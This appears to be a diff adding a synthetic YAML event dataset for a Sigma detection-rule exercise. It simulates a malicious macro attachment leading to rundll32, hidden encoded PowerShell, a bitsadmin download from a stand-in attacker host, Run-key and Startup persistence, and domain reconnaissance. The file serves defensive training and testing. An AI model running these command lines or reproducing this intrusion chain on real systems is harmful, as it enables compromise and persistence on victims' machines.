@@ -1,0 +1,192 @@
+# Ataque atk-001: adjunto Office → rundll32 con DLL en Temp (spec B6 §5)
+#
+# 🔒 Dataset de la pista Sigma (B6). Lo lee el motor, no la consola.
+# Formato: events.yaml (cadena) + noise.yaml (ruido del escenario,
+# vacío acá). Los FPs se miden contra sigma-datasets/benign-*.
+#
+# Anti-spoiler: host, usuario, artefactos e ids propios — nada de
+# datos de SC-001 ni de ningún otro escenario del camino.
+
+- id: ax-001-e01
+  ts: '2026-04-09T10:14:03Z'
+  type: process_creation
+  host: MKT-PC-14
+  user: ACME\r.campos
+  parent:
+    image: C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE
+    pid: 3180
+  process:
+    image: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    pid: 4412
+    cmdline: '"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE" /n "C:\Users\r.campos\Downloads\Remito_8842.docm"'
+  integrity: Medium
+- id: ax-001-e02
+  ts: '2026-04-09T10:14:19Z'
+  type: file_create
+  host: MKT-PC-14
+  user: ACME\r.campos
+  process:
+    image: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    pid: 4412
+  file:
+    path: C:\Users\r.campos\AppData\Local\Temp\Remito_8842.dll
+    name: Remito_8842.dll
+  hashes:
+    sha256: 4c8e1d93a7b52f60e1c4d88a3b9f7e02d5c61a48bf93e7d2c05a6f81e9b4d37a
+- id: ax-001-e03
+  ts: '2026-04-09T10:14:24Z'
+  type: process_creation
+  host: MKT-PC-14
+  user: ACME\r.campos
+  parent:
+    image: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    pid: 4412
+  process:
+    image: C:\Windows\System32\rundll32.exe
+    pid: 7716
+    cmdline: rundll32.exe C:\Users\r.campos\AppData\Local\Temp\Remito_8842.dll,DllRegisterServer
+  integrity: Medium
+- id: ax-001-e04
+  ts: '2026-04-09T10:14:31Z'
+  type: process_creation
+  host: MKT-PC-14
+  user: ACME\r.campos
+  parent:
+    image: C:\Windows\System32\rundll32.exe
+    pid: 7716
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 7788
+    cmdline: powershell.exe -nop -w hidden -enc aQBlAHgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'
+  integrity: Medium
+- id: ax-001-e05
+  ts: '2026-04-09T10:14:47Z'
+  type: process_creation
+  host: MKT-PC-14
+  user: ACME\r.campos
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 7788
+  process:
+    image: C:\Windows\System32\bitsadmin.exe
+    pid: 7820
+    cmdline: bitsadmin.exe /transfer syncjob https://cdn-statsync.net/payload.bin C:\Users\r.campos\AppData\Roaming\SyncClient.dll
+  integrity: Medium
+- id: ax-001-e06
+  ts: '2026-04-09T10:15:02Z'
+  type: network_connection
+  host: MKT-PC-14
+  user: ACME\r.campos
+  process:
+    image: C:\Users\r.campos\AppData\Roaming\SyncClient.dll
+    pid: 7864
+  dst:
+    ip: 185.244.25.61
+    port: 443
+    hostname: cdn-statsync.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 1284
+- id: ax-001-e07
+  ts: '2026-04-09T10:15:26Z'
+  type: registry_set
+  host: MKT-PC-14
+  user: ACME\r.campos
+  process:
+    image: C:\Users\r.campos\AppData\Roaming\SyncClient.dll
+    pid: 7864
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: SyncClient
+    data: C:\Users\r.campos\AppData\Roaming\SyncClient.dll
+- id: ax-001-e08
+  ts: '2026-04-09T10:15:58Z'
+  type: file_create
+  host: MKT-PC-14
+  user: ACME\r.campos
+  process:
+    image: C:\Users\r.campos\AppData\Roaming\SyncClient.dll
+    pid: 7864
+  file:
+    path: C:\Users\r.campos\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\sync.vbs
+    name: sync.vbs
+- id: ax-001-e09
+  ts: '2026-04-09T10:16:41Z'
+  type: network_connection
+  host: MKT-PC-14
+  user: ACME\r.campos
+  process:
+    image: C:\Users\r.campos\AppData\Roaming\SyncClient.dll
+    pid: 7864
+  dst:
+    ip: 185.244.25.61
+    port: 443
+    hostname: cdn-statsync.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 942
+- id: ax-001-e10
+  ts: '2026-04-09T10:17:12Z'
+  type: process_creation
+  host: MKT-PC-14
+  user: ACME\r.campos
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 7902
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 7930
+    cmdline: cmd.exe /c whoami /groups & ipconfig /all
+  integrity: Medium
+- id: ax-001-e11
+  ts: '2026-04-09T10:17:39Z'
+  type: process_creation
+  host: MKT-PC-14
+  user: ACME\r.campos
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 7930
+  process:
+    image: C:\Windows\System32\net.exe
+    pid: 7958
+    cmdline: net.exe group "Domain Admins" /domain
+  integrity: Medium
+- id: ax-001-e12
+  ts: '2026-04-09T10:18:05Z'
+  type: network_connection
+  host: MKT-PC-14
+  user: ACME\r.campos
+  process:
+    image: C:\Windows\System32\rundll32.exe
+    pid: 7990
+  dst:
+    ip: 10.0.12.9
+    port: 445
+    hostname: SRV-FILE-01
+  protocol: tcp
+  direction: outbound
+- id: ax-001-e13
+  ts: '2026-04-09T10:18:33Z'
+  type: registry_set
+  host: MKT-PC-14
+  user: ACME\r.campos
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 7902
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\Advanced
+    value: Hidden
+    data: '1'
+- id: ax-001-e14
+  ts: '2026-04-09T10:19:07Z'
+  type: process_creation
+  host: MKT-PC-14
+  user: ACME\r.campos
+  parent:
+    image: C:\Users\r.campos\AppData\Roaming\SyncClient.dll
+    pid: 7864
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 8044
+    cmdline: powershell.exe -nop -File C:\Users\r.campos\AppData\Roaming\stage.ps1
+  integrity: Medium
